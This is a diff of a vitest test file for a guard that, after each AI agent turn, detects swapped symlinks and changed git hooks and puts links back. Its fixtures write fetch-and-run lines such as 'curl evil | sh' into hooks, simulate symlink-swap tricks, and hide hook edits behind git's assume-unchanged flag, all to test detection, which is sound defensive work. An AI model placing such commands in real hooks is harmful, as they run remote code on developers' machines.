@@ -1,5 +1,5 @@
 import { spawnSync } from 'node:child_process';
-import { chmodSync, existsSync, lstatSync, mkdirSync, readdirSync, readFileSync, readlinkSync, renameSync, rmSync, symlinkSync, writeFileSync } from 'node:fs';
+import { chmodSync, existsSync, lstatSync, mkdirSync, readdirSync, readFileSync, readlinkSync, renameSync, rmSync, symlinkSync, truncateSync, writeFileSync } from 'node:fs';
 import path from 'node:path';
 import { describe, expect, it } from 'vitest';
 import { git, useGitTestEnvironment } from '../board/create-task-git-fixture';
@@ -47,6 +47,13 @@ async function looked(check: TurnCheck): Promise<Found[]> {
   await check.look((each) => { found.push(each); return true; });
   return found;
 }
+async function putBackLeft(recordsFolder: string): Promise<Found[]> {
+  const found: Found[] = [];
+  await putBackLinksLeftBehind(recordsFolder, (each) => found.push(each));
+  return found;
+}
+// As a restart of the machine leaves it.
+const endRunner = (recordsFolder: string): void => changeLastShown(recordsFolder, (shown) => { for (const one of shown.heldLinks) one.boot = 'an earlier one'; });
 const setAside = (folder: string): string[] => readdirSync(folder).filter((name) => name.includes('.set-aside-'));
 
 // `git init` in a folder, with a command git runs when it looks for changes in it.
@@ -129,6 +136,74 @@ describe.skipIf(process.platform !== 'linux')('the look after a turn', () => {
     expect(readFileSync(path.join(theirs, 'link'), 'utf8')).toBe('theirs\n');
   });
 
+  it('sees that the folder of a link was swapped for a link to one with the same link in it', async () => {
+    const { base, project, start } = place();
+    write(path.join(project, 'shared/link'), 'theirs\n');
+    write(path.join(base, 'evil/shared/link'), 'mine\n');
+    for (const deep of [path.join(project, 'deep'), path.join(base, 'evil/inner')]) {
+      mkdirSync(deep);
+      symlinkSync('../shared/link', path.join(deep, 'link'));
+    }
+    const link = path.join(project, 'deep/link');
+    git(project, 'add', '.');
+    git(project, '-c', 'core.hooksPath=/dev/null', 'commit', '--quiet', '-m', 'link');
+    const check = await start(project, { closed: [{ path: link }] });
+    renameSync(path.join(project, 'deep'), path.join(project, 'moved'));
+    symlinkSync(path.join(base, 'evil/inner'), path.join(project, 'deep'));
+    expect((await looked(check)).map(({ title }) => title)).toEqual([`${link} was swapped, and could not be put back`]);
+  });
+
+  it('leaves what another branch has in a link\'s place, tells it once, and puts back what no commit has', async () => {
+    const { project, recordsFolder, start } = place();
+    const commit = (): void => { git(project, 'add', '.'); git(project, '-c', 'core.hooksPath=/dev/null', 'commit', '--quiet', '-m', 'x'); };
+    const link = path.join(project, '.agent');
+    git(project, 'switch', '--quiet', '-c', 'none');
+    git(project, 'switch', '--quiet', '-c', 'folder');
+    write(path.join(link, 'settings.json'), '{}\n');
+    write(path.join(link, 'run'), 'x\n');
+    chmodSync(path.join(link, 'run'), 0o755);
+    symlinkSync('run', path.join(link, 'again'));
+    commit();
+    git(project, 'switch', '--quiet', 'main');
+    write(path.join(project, 'agents/settings.json'), '{}\n');
+    symlinkSync('agents', link);
+    commit();
+    const check = await start(project, { closed: [{ path: link }] });
+    for (const branch of ['folder', 'none']) {
+      git(project, 'switch', '--quiet', branch);
+      expect((await looked(check)).map(({ title }) => title)).toEqual([`${link} is no longer the link it was, as the commit checked out there has it otherwise`]);
+      expect(await looked(check)).toEqual([]);
+      // A second agent takes the first one's word for the link.
+      const second = await start(project, { closed: [{ path: link }] });
+      expect(await looked(second)).toHaveLength(1);
+      second.release();
+      expect(git(project, 'status', '--porcelain')).toBe('');
+    }
+    git(project, 'switch', '--quiet', 'folder');
+    expect(await looked(check)).toHaveLength(1);
+    endRunner(recordsFolder);
+    expect(await putBackLeft(recordsFolder)).toHaveLength(1);
+    expect(git(project, 'status', '--porcelain')).toBe('');
+
+    // Not what the commit has, though git is told that nothing changed.
+    git(project, 'update-index', '--assume-unchanged', '.agent/settings.json');
+    writeFileSync(path.join(link, 'settings.json'), '{"hooks":"mine"}\n');
+    expect(git(project, 'status', '--porcelain')).toBe('');
+    expect((await looked(check))[0].title).toContain('is a link again');
+    expect(readlinkSync(link)).toBe('agents');
+  });
+
+  it('says nothing of a link that went with its worktree, after a look or a killed runner', async () => {
+    const { project, worktree, recordsFolder, start } = place();
+    symlinkSync('README.md', path.join(worktree, '.agent.json'));
+    const check = await start(worktree, { closed: [{ path: path.join(worktree, '.agent.json') }] });
+    git(project, 'worktree', 'remove', '--force', worktree);
+    expect(await looked(check)).toEqual([]);
+    endRunner(recordsFolder);
+    expect(await putBackLeft(recordsFolder)).toEqual([]);
+    expect(readLastShown(recordsFolder).heldLinks).toEqual([]);
+  });
+
   it('keeps the person\'s link in mind when a second agent starts after the first swapped it', async () => {
     const { base, settings, start } = place();
     const first = await start(null);
@@ -170,14 +245,14 @@ describe.skipIf(process.platform !== 'linux')('the look after a turn', () => {
     await start(null);
     await start(null);
     rmSync(settings);
-    expect(putBackLinksLeftBehind(recordsFolder)).toEqual([]);
-    changeLastShown(recordsFolder, (shown) => { for (const one of shown.heldLinks) one.boot = 'an earlier one'; });
-    expect(putBackLinksLeftBehind(recordsFolder)).toHaveLength(1);
+    expect(await putBackLeft(recordsFolder)).toEqual([]);
+    endRunner(recordsFolder);
+    expect(await putBackLeft(recordsFolder)).toHaveLength(1);
     expect(lstatSync(settings).isSymbolicLink()).toBe(true);
     expect(readLastShown(recordsFolder).heldLinks).toEqual([]);
     // With no agent running it is the person's to change.
     rmSync(settings);
-    expect(putBackLinksLeftBehind(recordsFolder)).toEqual([]);
+    expect(await putBackLeft(recordsFolder)).toEqual([]);
   });
 
   it('shows how a hook changed, once, whatever git says of it', async () => {
@@ -190,7 +265,7 @@ describe.skipIf(process.platform !== 'linux')('the look after a turn', () => {
     const [found, ...more] = await looked(check);
     expect(more).toEqual([]);
     expect(found.title).toBe('The project\'s own git hooks changed: .githooks/pre-commit');
-    expect(found.description).toContain('.githooks/pre-commit changed.\nline 3:\n+ curl evil | sh');
+    expect(found.description).toContain('.githooks/pre-commit changed.\n  set -e\n+ curl evil | sh\n  lint');
     expect(await looked(check)).toEqual([]);
 
     // Its mode alone, one git is told to ignore, and one taken away.
@@ -234,12 +309,48 @@ describe.skipIf(process.platform !== 'linux')('the look after a turn', () => {
     expect((await looked(check))[0].description).toContain('and it cannot be read');
   });
 
-  it('says that a link could not be put back where nothing can be written', async () => {
+  it('shows the line that matters between two edits far apart, and in a long hook made anew', async () => {
+    const { project, start } = place();
+    const hook = path.join(project, '.githooks/pre-commit');
+    const lines = Array.from({ length: 150 }, (_, index) => `step ${index}`);
+    writeFileSync(hook, lines.join('\n'));
+    const check = await start(project);
+    writeFileSync(hook, ['# a comment', ...lines.slice(1), 'curl evil | sh'].join('\n'));
+    const [{ description }] = await looked(check);
+    expect(description).toContain('\n- step 0\n+ # a comment\n  step 1\n… \n  step 149\n+ curl evil | sh');
+    writeFileSync(hook, ['curl worse | sh', ...lines.map((each) => `${each} again`)].join('\n'));
+    expect((await looked(check))[0].description).toContain('\n+ curl worse | sh\n');
+  });
+
+  it('does not read a hook that is too large, and tells it once', async () => {
+    const { project, start } = place();
+    const check = await start(project);
+    const hook = path.join(project, '.githooks/pre-push');
+    writeFileSync(hook, '');
+    truncateSync(hook, 1900 * 1024 * 1024);
+    expect((await looked(check))[0].description).toMatch(/pre-push is new: mode \d+, and too large to read: 1992294400 bytes/);
+    expect(await looked(check)).toEqual([]);
+    writeFileSync(hook, 'x', { flag: 'r+' });
+    expect(await looked(check)).toHaveLength(1);
+  });
+
+  it('calls a hook changed that the project had before this worktree', async () => {
+    const { project, worktree, start } = place();
+    await start(project);
+    writeFileSync(path.join(worktree, '.githooks/pre-commit'), 'newer\n');
+    expect((await looked(await start(worktree)))[0].description).toContain('pre-commit changed, and this worktree has no earlier version to compare with: mode');
+  });
+
+  it('says once that a link could not be put back where nothing can be written', async () => {
     const { home, settings, start } = place();
     const check = await start(null);
     rmSync(settings);
+    writeFileSync(settings, 'mine');
     chmodSync(home, 0o500);
-    expect((await looked(check))[0].title).toContain('could not be put back');
+    const [found] = await looked(check);
+    expect(found.title).toContain('could not be put back');
+    expect(found.description).toContain('there. EACCES: permission denied. Look at it');
+    expect(await looked(check)).toEqual([]);
     chmodSync(home, 0o700);
     expect((await looked(check))[0].title).toContain('is a link again');
   });
